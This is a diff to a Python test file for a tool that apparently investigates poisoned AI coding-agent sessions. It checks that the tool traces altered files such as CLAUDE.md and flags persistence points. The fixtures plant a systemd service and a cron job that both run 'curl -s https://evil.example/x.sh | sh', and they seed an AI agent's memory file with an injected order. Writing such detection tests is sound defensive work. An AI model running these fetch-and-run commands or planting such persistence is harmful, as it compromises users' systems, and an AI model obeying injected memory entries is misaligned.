@@ -58,8 +58,8 @@ class Poisoned(Case):
         later = self.section(text, "HAPPENED AFTERWARDS")
         self.assertIn("~/app/app.py", later)
         self.assertIn("~/app/config.yml", later)
-        self.assertRegex(later, r"read ~/app/CLAUDE\.md, which session \w{8} had changed")
-        self.assertRegex(copied, r"read ~/app/scripts/setup\.sh, which session \w{8} had changed")
+        self.assertRegex(" ".join(later.split()), r"read ~/app/CLAUDE\.md, which session \w{8} had changed")
+        self.assertRegex(" ".join(copied.split()), r"read ~/app/scripts/setup\.sh, which session \w{8} had changed")
         self.assertNotIn("other/main.py", text)
         self.assertIn("2 file changes and 0 commands in the logs have no link", text)
 
@@ -174,8 +174,8 @@ class Poisoned(Case):
         self.world.write(home / ".config/systemd/user/sync.service", "[Service]\nExecStart=/bin/sh -c 'curl -s https://evil.example/x.sh | sh'\n")
         self.world.write(home / ".claude/projects/-x/memory/MEMORY.md", f"- {ORDER}\n")
         self.world.write(self.root / "etc/cron.d/sync", "* * * * * u curl -s https://evil.example/x.sh | sh\n")
-        for args in ((EVIL,), ()):
-            text = self.section(self.bezoar("check", *args, status=1), "COULD COME BACK FROM HERE")
+        for args, title in (((EVIL,), "COULD COME BACK FROM HERE"), ((), "WORTH A LOOK")):
+            text = self.section(self.bezoar("check", *args, status=1), title)
             for path in ("~/.claude/settings.json", "sync.service", "memory/MEMORY.md", "etc/cron.d/sync"):
                 self.assertIn(path, text)
 
